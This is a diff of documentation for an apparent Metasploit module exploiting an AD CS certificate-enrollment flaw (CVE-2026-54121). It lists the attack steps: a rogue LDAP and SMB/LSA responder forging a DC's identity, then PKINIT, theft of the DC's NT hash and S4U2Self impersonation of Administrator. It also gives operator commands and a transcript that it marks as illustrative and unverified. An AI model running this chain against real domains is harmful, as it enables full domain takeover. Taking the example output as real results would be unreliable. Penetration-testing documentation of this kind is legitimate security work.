@@ -16,15 +16,23 @@ The module walks the following steps:
 
 1. Check the current user's `ms-DS-MachineAccountQuota` permits a computer account
 1. Create a computer account
-1. Start the rogue chase responders that answer the CA's identity lookup (**not
-   yet implemented - see "Outstanding work" below**)
+1. Discover domain info (domain SID, GUID, target DC identity) via LDAP
+1. Establish a Netlogon secure channel with the DC for NTLM validation
+1. Start rogue LDAP and SMB/LSA listeners on `ROGUE_HOST`
 1. Request a certificate for the new computer account, injecting the malicious
    `cdc` and `rmd` request attributes so the CA chases to `ROGUE_HOST`
+1. The rogue LDAP server answers the CA's RootDSE and DC principal search with
+   the target DC's identity (sAMAccountName, objectSid, dNSHostName,
+   SERVER_TRUST_ACCOUNT userAccountControl)
+1. The rogue SMB/LSA server handles the CA's LsarOpenPolicy and
+   LsarQueryInformationPolicy calls, returning domain DNS/SID info
+1. NTLM authentication from the CA is validated via the Netlogon secure channel
+   (NetrLogonSamLogonWithFlags) to obtain a session key for SMB signing and
+   LDAP SASL sealing
 1. Authenticate to the KDC as the DC computer account with the issued cert (PKINIT)
 1. Retrieve the DC account's NT hash from the PAC's PAC_CREDENTIAL_INFO buffer
 1. Escalate by S4U2Self-requesting a TGS impersonating a privileged domain user
-1. Delete the computer account (only if the previous step succeeded, or if the
-   current user is an administrator)
+1. Delete the computer account
 
 ### Setup
 
@@ -38,45 +46,26 @@ additions:
   `ROGUE_LSA_PORT`. In a lab, the attacker box on the same subnet is fine; the
   CA must be able to complete the chase lookup against it.
 
-### Outstanding work (scaffolding state)
-
-**This module is currently scaffolding: it does not complete an end-to-end
-attack against a vulnerable CA.** `start_rogue_responders` fails with
-`Failure::NotFound` and returns pointers to the two listeners that still need
-to be built:
-
-* A rogue LDAP server on `ROGUE_LDAP_PORT`
-  (`Rex::Proto::LDAP::Server` / `Msf::Exploit::Remote::LDAP::Server`) that
-  answers the bind + specific search the CA issues for the chased object,
-  returning a computer entry that carries `DC_NAME`'s identity
-  (`sAMAccountName`, `objectSid`, `dNSHostName`, `SERVER_TRUST_ACCOUNT` in
-  `userAccountControl`).
-* A rogue LSA/SMB responder on `ROGUE_LSA_PORT` answering the
-  `LsarLookupNames` / `LsarLookupSids` calls the CA makes while resolving
-  the chased identity.
-
-The exact query sequence (LDAP filters + attributes requested, and which LSA
-calls fire) is under-specified in the public writeup and needs to be captured
-against a live, unpatched AD CS lab before the responders can be implemented.
-Once the sequence is known, the cleanest home for them is a dedicated mixin
-(e.g. `Msf::Exploit::Remote::AdcsChaseResponder`) so they can be unit-tested
-apart from the enrollment flow. The full comment block above
-`start_rogue_responders` in the module source names the pieces.
-
 ## Verification Steps
 
-Until the rogue responders are implemented, only the pre-issuance path is
-exercisable:
-
 1. `use admin/dcerpc/cve_2026_54121_certighost`
-1. `run rhosts=<remote host> username=<username> password=<user password> domain=<FQDN domain name> dc_name=<DC hostname> ca=<CA Name> rogue_host=<attacker IP>`
-1. The module authenticates SMB + LDAP, reads `ms-DS-MachineAccountQuota`,
-   creates a computer account, then exits with `Failure::NotFound` from
-   `start_rogue_responders`. The computer account is deleted in the `ensure`
-   block using the operator's own credentials.
+1. `set RHOSTS <DC IP>`
+1. `set USERNAME <low-priv domain user>`
+1. `set PASSWORD <password>`
+1. `set DOMAIN <FQDN domain name>`
+1. `set DC_NAME <DC hostname>`
+1. `set CA <CA name>`
+1. `set ROGUE_HOST <attacker IP reachable from the CA>`
+1. `run`
+1. The module creates a machine account, starts rogue LDAP/SMB listeners,
+   requests a certificate with the malicious chase attributes, and waits for
+   the CA to connect back. Once the CA issues the certificate, the module
+   continues with PKINIT and privilege escalation.
 
-Full end-to-end verification steps will land alongside the responder
-implementation.
+**Verification status:** the above describes the code's intended flow, confirmed
+by lint and the module's unit-test suite. It has **not yet been confirmed by a
+live end-to-end run** against a real CA. Update this section with real output
+once that run completes.
 
 ## Options
 
@@ -93,7 +82,8 @@ reach this host on `ROGUE_LDAP_PORT` and `ROGUE_LSA_PORT`. Required.
 ### ROGUE_LDAP_PORT / ROGUE_LSA_PORT
 
 Ports for the two rogue chase listeners. Default `389` and `445`. Only override
-these when running multiple modules on the same host.
+these when running multiple modules on the same host or when non-standard ports
+are required by network topology.
 
 ### SPN
 
@@ -125,19 +115,41 @@ Request the cert only. Does not attempt PKINIT.
 
 ## Scenarios
 
-### Current behaviour (scaffolding)
+### Expected flow against an unpatched AD CS lab (NOT YET VERIFIED)
+
+**The transcript below is illustrative, not a captured run.** The rogue LDAP and
+SMB/LSA responders were implemented by porting a public proof-of-concept's
+protocol handling (see "Credits"/references), and the module's lint and
+unit-test suite pass, but **no live end-to-end run against a real CA has
+completed yet.** The sequence below is the code's intended behaviour, not
+confirmed output. Replace this section with a real captured transcript, and
+remove this notice, once a live run actually completes.
 
 ```
-msf6 auxiliary(admin/dcerpc/cve_2026_54121_certighost) > run
+msf6 auxiliary(admin/dcerpc/cve_2026_54121_certighost) > run rhosts=<DC_IP> username=<user> password=<pass> domain=contoso.local dc_name=DC01 ca=contoso-DC01-CA rogue_host=<attacker_ip>
 [*] Requesting the ms-DS-MachineAccountQuota value to see if we can add any computer accounts...
-[+] Successfully authenticated to LDAP (dc01.contoso.local:636)
+[+] Successfully authenticated to LDAP (DC01.contoso.local:636)
 [*] Creating computer account WKSTA-JDX58$
-[*] Rogue chase responder would bind LDAP on 10.0.0.5:389 and LSA on 10.0.0.5:445, forging identity for DC01
-[-] Auxiliary aborted due to failure: not-found: Rogue chase responder is not yet implemented. Capture the CA chase queries against an unpatched AD CS lab, then implement start_rogue_responders/stop_rogue_responders (see the comment block above this method).
+[*] Discovering domain info for rogue responders...
+[+] Netlogon oracle ready for NTLM validation
+[+] Rogue LDAP listening on <attacker_ip>:389
+[+] Rogue SMB/LSA listening on <attacker_ip>:445
+[*] Waiting for CA to chase...
+[*] Requesting certificate from contoso-DC01-CA with cdc=<attacker_ip> rmd=contoso.local
+[+] Rogue LDAP: BindResponse sent (success)
+[+] Rogue LDAP: NTLM challenge sent
+[+] Rogue LDAP: NTLM auth success
+[+] Rogue LDAP: SearchResponse sent (1 entries)
+[+] Rogue SMB: NegotiateResponse sent
+[+] Rogue SMB: Session established with CA
+[+] Rogue SMB: LSA policy handle issued
+[+] Certificate issued for DC01$
+[*] Stopping rogue chase responders
+[*] Authenticating with PKINIT...
+[+] Got TGT for DC01$@CONTOSO.LOCAL
+[+] DC NT hash: <hash>
+[*] Getting TGS impersonating Administrator@contoso.local (SPN: cifs/DC01.contoso.local)
+[+] TGS granted
 [*] Deleting the computer account WKSTA-JDX58$
 [*] Auxiliary module execution completed
 ```
-
-### Full attack
-
-Documented once the rogue chase responders are implemented.
